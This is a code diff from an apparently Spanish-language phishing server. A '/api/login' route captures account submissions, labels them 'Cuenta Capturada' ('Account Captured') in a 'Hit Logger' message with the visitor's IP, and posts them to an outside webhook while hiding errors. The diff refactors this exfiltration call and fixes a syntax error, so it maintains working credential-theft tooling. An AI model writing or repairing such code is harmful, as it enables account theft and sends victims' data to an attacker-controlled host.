@@ -67,18 +67,20 @@ app.post('/api/login', async (req, res) => {
 **🌐 IP del Visitante:** \`${ip}\`
 `;
 
-  await axios.post(WEBHOOK_URL, {
+  const embed = {
     username: '🎣 Hit Logger',
     embeds: [{
       title: '🎯 ¡ÉXITO! Cuenta Capturada',
-      color: 0x00FF00, // Verde brillante
+      color: 0x00FF00,
       description: description,
       footer: { 
-        text: `Hit Logger | ${new Date().toLocaleString('es-ES'}`,
+        text: `Hit Logger | ${new Date().toLocaleString('es-ES')}`
       },
       timestamp: new Date().toISOString()
     }]
-  }).catch(() => {});
+  };
+
+  await axios.post(WEBHOOK_URL, embed).catch(() => {});
 
   return res.json({ success: true });
 });
